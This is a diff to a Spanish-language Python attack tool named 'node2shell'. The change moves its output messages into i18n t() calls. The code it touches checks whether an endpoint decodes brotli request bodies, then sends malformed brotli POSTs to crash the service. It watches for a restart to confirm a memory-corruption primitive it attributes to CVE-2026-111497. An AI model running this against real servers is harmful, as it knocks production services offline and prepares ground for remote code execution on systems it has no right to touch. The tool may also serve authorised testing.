@@ -12,6 +12,7 @@ Dos pasos explícitos:
 El RCE no se afirma: sin PoC público de grooming de heap, un crash
 observable afirma «primitiva de corrupción reproducible», no shell.
 """
+from i18n import t
 import argparse
 import socket
 import ssl
@@ -140,45 +141,33 @@ def _malformados():
 
 def comprobacion(url, seco):
     if seco:
-        print("Plan: GET de huella + POST plano + POST brotli valido al "
-              "endpoint; compara codigos para ver si decodifica br "
-              "(sin impacto en el objetivo)")
+        print(('Plan: ' + t('node.comprobacion.plan', 'GET de huella + POST plano + POST brotli valido al endpoint; compara codigos para ver si decodifica br (sin impacto en el objetivo)')))
         return 0
     if brotli is None:
-        print("Error: falta el modulo python 'brotli' (pip install brotli)",
+        print((t('node.comprobacion.missing_brotli', "Error: falta el modulo python 'brotli' (pip install brotli)")),
               file=sys.stderr)
         return 2
     estado, powered, ct = _fingerprint(url)
     if estado is None:
-        print(f"SERVICIO_NO_RESPONDE en {url} ({ct})")
+        print((t('node.comprobacion.unresponsive', 'SERVICIO_NO_RESPONDE en {value} ({detail})', value=url, detail=ct)))
         return 3
-    print(f"[i] huella: HTTP {estado} X-Powered-By={powered or '(ninguna)'} "
-          f"Content-Type={ct}")
+    print(('[i] ' + t('node.comprobacion.fingerprint', 'huella: HTTP {value} X-Powered-By={detail} Content-Type={extra}', value=estado, detail=powered or t('node.comprobacion.no_powered_by', '(ninguna)'), extra=ct)))
     base = _plano(url)
-    print(f"[i] POST plano -> {base}")
+    print(('[i] ' + t('node.comprobacion.plain_post', 'POST plano -> {value}', value=base)))
     br = _post_br(url, _valido())
-    print(f"[i] POST brotli valido -> {br}")
+    print(('[i] ' + t('node.comprobacion.valid_brotli', 'POST brotli valido -> {value}', value=br)))
     trivial = _post_br(url, brotli.compress(b""))
-    print(f"[i] POST brotli trivial -> {trivial}")
+    print(('[i] ' + t('node.comprobacion.trivial_brotli', 'POST brotli trivial -> {value}', value=trivial)))
     if br in ("RESET", "TIMEOUT") or trivial in ("RESET", "TIMEOUT"):
-        print("fase: comprobacion — VEREDICTO: EL_POST_BROTLI_TUMBO_EL_"
-              "SERVICIO — ya es evidencia fuerte; pasa a 'ataque' para "
-              "reproducirlo y confirmar con monitor de reinicio")
+        print((t('node.comprobacion.service_crashed', "fase: comprobacion — VEREDICTO: EL_POST_BROTLI_TUMBO_EL_SERVICIO — ya es evidencia fuerte; pasa a 'ataque' para reproducirlo y confirmar con monitor de reinicio")))
         return 0
     if isinstance(br, str) or isinstance(trivial, str):
-        print("fase: comprobacion — INCONCLUSIVE: fallo de red no "
-              "clasificable (no asumir negativo por timeout)")
+        print((t('node.comprobacion.network_inconclusive', 'fase: comprobacion — INCONCLUSIVE: fallo de red no clasificable (no asumir negativo por timeout)')))
         return 3
     if br // 100 == base // 100 if isinstance(base, int) else br < 500:
-        print("fase: comprobacion — VEREDICTO: EXPUESTO_A_BROTLI — el "
-              "endpoint acepta y processa Content-Encoding: br (via de "
-              "llegada de CVE-2026-111497). Ejecuta 'ataque' para la "
-              "primitiva.")
+        print((t('node.comprobacion.brotli_exposed', "fase: comprobacion — VEREDICTO: EXPUESTO_A_BROTLI — el endpoint acepta y processa Content-Encoding: br (via de llegada de CVE-2026-111497). Ejecuta 'ataque' para la primitiva.")))
         return 0
-    print("fase: comprobacion — VEREDICTO: NO_DECODIFICA_BROTLI — el "
-          "endpoint rechaza Content-Encoding: br; no expuesto por la via "
-          "de cuerpo de peticion (queda la via fetch(), no testeable "
-          "desde fuera)")
+    print((t('node.comprobacion.brotli_rejected', 'fase: comprobacion — VEREDICTO: NO_DECODIFICA_BROTLI — el endpoint rechaza Content-Encoding: br; no expuesto por la via de cuerpo de peticion (queda la via fetch(), no testeable desde fuera)')))
     return 1
 
 
@@ -203,19 +192,14 @@ def _monitor_reboot(url):
 
 def ataque(url, seco):
     if seco:
-        print(f"Plan: baseline de 2 POSTs validos, hasta {MAX_SONDAS} POSTs "
-              f"brotli malformados en trozos de 1 byte con {PAUSA}s de pausa "
-              f"y chequeos de salud entre sondas; si una sonda tumba el "
-              f"servicio, vigilar su resurreccion hasta {VENTANA_REBOOT}s "
-              "(puede haber caida breve del servicio propio)")
+        print(('Plan: ' + t('node.ataque.plan', 'baseline de 2 POSTs validos, hasta {value} POSTs brotli malformados en trozos de 1 byte con {detail}s de pausa y chequeos de salud entre sondas; si una sonda tumba el servicio, vigilar su resurreccion hasta {extra}s (puede haber caida breve del servicio propio)', value=MAX_SONDAS, detail=PAUSA, extra=VENTANA_REBOOT)))
         return 0
     if brotli is None:
-        print("Error: falta el modulo python 'brotli'", file=sys.stderr)
+        print((t('node.ataque.missing_brotli', "Error: falta el modulo python 'brotli'")), file=sys.stderr)
         return 2
     b1, b2 = _plano(url), _plano(url)
     if b1 in ("RESET", "TIMEOUT") and b2 in ("RESET", "TIMEOUT"):
-        print(f"fase: ataque — SERVICIO_YA_CAIDO_ANTES_DE_LA_SONDA "
-              f"(baseline {b1}/{b2}): resultado no atribuible")
+        print((t('node.ataque.already_down', 'fase: ataque — SERVICIO_YA_CAIDO_ANTES_DE_LA_SONDA (baseline {value}/{detail}): resultado no atribuible', value=b1, detail=b2)))
         return 3
     print(f"[i] baseline: {b1} / {b2}")
     sondas = 0
@@ -226,44 +210,27 @@ def ataque(url, seco):
                 break
             sondas += 1
             r = _post_br(url, stream, trozo)
-            print(f"[i] sonda {sondas} «{nombre}» x{repeticion} -> {r}")
+            print(('[i] ' + t('node.ataque.probe', 'sonda {value} «{detail}» x{extra} -> {context}', value=sondas, detail=nombre, extra=repeticion, context=r)))
             if r in ("RESET", "TIMEOUT", "SSLERR"):
                 salud = _plano(url)
                 if salud in ("RESET", "TIMEOUT"):
-                    print(f"[i] salud tras la sonda: {salud} — monitor de "
-                          f"reinicio cada 5 s hasta {VENTANA_REBOOT} s...")
+                    print(('[i] ' + t('node.ataque.health', 'salud tras la sonda: {value} — monitor de reinicio cada 5 s hasta {detail} s...', value=salud, detail=VENTANA_REBOOT)))
                     revive = _monitor_reboot(url)
                     if revive is not None:
                         clase = ("RESTART_RAPIDO" if revive <= 15 else
                                  "RESTART_LENTO")
-                        print(f"fase: ataque — VEREDICTO: CRASH_CONFIRMED "
-                              f"({clase}, revivio a los {revive} s) — la "
-                              f"sonda «{nombre}» tumbó el proceso y el "
-                              "supervisor lo resucitó: primitiva de "
-                              "corrupción de memoria reproducible "
-                              "(CVE-2026-111497). El RCE exige grooming "
-                              "de heap no publicado.")
+                        print((t('node.ataque.crash_confirmed', 'fase: ataque — VEREDICTO: CRASH_CONFIRMED ({value}, revivio a los {detail} s) — la sonda «{extra}» tumbó el proceso y el supervisor lo resucitó: primitiva de corrupción de memoria reproducible (CVE-2026-111497). El RCE exige grooming de heap no publicado.', value=clase, detail=revive, extra=nombre)))
                         return 0
-                    print("fase: ataque — VEREDICTO: INCONCLUSIVE "
-                          "(NO_RECUPERADO en 60 s): no se puede atribuir "
-                          "el crash; revisa el supervisor antes de "
-                          "concluir")
+                    print((t('node.ataque.not_recovered', 'fase: ataque — VEREDICTO: INCONCLUSIVE (NO_RECUPERADO en 60 s): no se puede atribuir el crash; revisa el supervisor antes de concluir')))
                     return 3
-                print("[i] el servicio aguanto (salud OK tras reset de la "
-                      "conexion): el reset puede ser del parser, no del "
-                      "proceso")
+                print(('[i] ' + t('node.ataque.survived', 'el servicio aguanto (salud OK tras reset de la conexion): el reset puede ser del parser, no del proceso')))
             else:
                 app_errors += 1
             time.sleep(PAUSA)
     if app_errors == sondas:
-        print("fase: ataque — VEREDICTO: APP_ERROR — el proceso respondio "
-              "a todas las sondas (aunque sea con 4xx/5xx): no hay "
-              "evidencia de caida de proceso")
+        print((t('node.ataque.app_error', 'fase: ataque — VEREDICTO: APP_ERROR — el proceso respondio a todas las sondas (aunque sea con 4xx/5xx): no hay evidencia de caida de proceso')))
         return 1
-    print("fase: ataque — VEREDICTO: PRIMITIVA_NO_OBSERVADA — el servicio "
-          "proceso las sondas sin caer (puede estar parcheado, no "
-          "decodificar en streaming, o que el crash necesite el stream "
-          "exacto del PoC)")
+    print((t('node.ataque.primitive_not_observed', 'fase: ataque — VEREDICTO: PRIMITIVA_NO_OBSERVADA — el servicio proceso las sondas sin caer (puede estar parcheado, no decodificar en streaming, o que el crash necesite el stream exacto del PoC)')))
     return 1
 
 
@@ -272,21 +239,20 @@ def main(argv=None):
     sub = ap.add_subparsers(dest="modo", required=True)
     n = sub.add_parser("node2shell")
     n.add_argument("--url", required=True,
-                   help="endpoint que procesa cuerpos (ej. https://x:3000/"
-                        "submit-form)")
+                   help=(t('node.main.url_help', 'endpoint que procesa cuerpos (ej. https://x:3000/submit-form)')))
     n.add_argument("--accion", choices=["comprobacion", "ataque"],
                    default="comprobacion")
     n.add_argument("--dry-run", action="store_true")
     a = ap.parse_args(argv)
     if not a.url.startswith(("http://", "https://")):
-        print("Error: --url debe empezar por http(s)://", file=sys.stderr)
+        print((t('node.main.invalid_url', 'Error: --url debe empezar por http(s)://')), file=sys.stderr)
         return 2
     try:
         if a.accion == "ataque":
             return ataque(a.url, a.dry_run)
         return comprobacion(a.url, a.dry_run)
     except KeyboardInterrupt:
-        print("\n[interrumpido]", file=sys.stderr)
+        print(('\n' + t('node.main.interrupted', '[interrumpido]')), file=sys.stderr)
         return 3
 
 
